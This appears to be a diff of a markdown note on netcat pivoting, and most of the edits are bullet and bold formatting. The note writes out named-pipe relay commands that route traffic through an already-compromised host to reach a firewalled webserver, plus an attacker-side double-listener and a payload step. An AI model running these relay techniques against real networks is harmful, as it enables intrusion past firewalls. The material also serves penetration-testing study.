@@ -1,8 +1,8 @@
 knowns:
 
-targetip targetport (webserver will be 80 and/or 443)
-pivotip
-attacker2ip
+* targetip targetport (webserver will be 80 and/or 443)
+* pivotip
+* attacker2ip
 
 in the attacker2 terminal, set-up a double-listener:
 
@@ -17,6 +17,7 @@ in pivot terminal, set-up the relay:
 `nc -nv -l -p port1 < p-pipe | nc -nv targetip targetport > p-pipe`
 
 note the connection established in attacker2 terminal:
+
 `connect to attacker2ip from (unknown) pivotip`
 
 send payload from attacker1 terminal:
@@ -31,10 +32,11 @@ send payload from attacker1 terminal:
 </html>`
 
 
-example: 
-targetip is a webserver on 55.55.55.55:80
-pivotip is a server, say 44.44.44.44, that you've already compromised but has different firewall settings from the webserver, and communicates with the webserver.
-attacker2ip is 1.1.1.1
+**example: **
+
+* targetip is a webserver on 55.55.55.55:80
+* pivotip is a server, say 44.44.44.44, that you've already compromised but has different firewall settings from the webserver, and communicates with the webserver.
+* attacker2ip is 1.1.1.1
 
 then, attackers has 2 terminals open, one for the payload, and one for the double-listener. starting with the double-listener's terminal, make the namedpipe and start netcat:
 
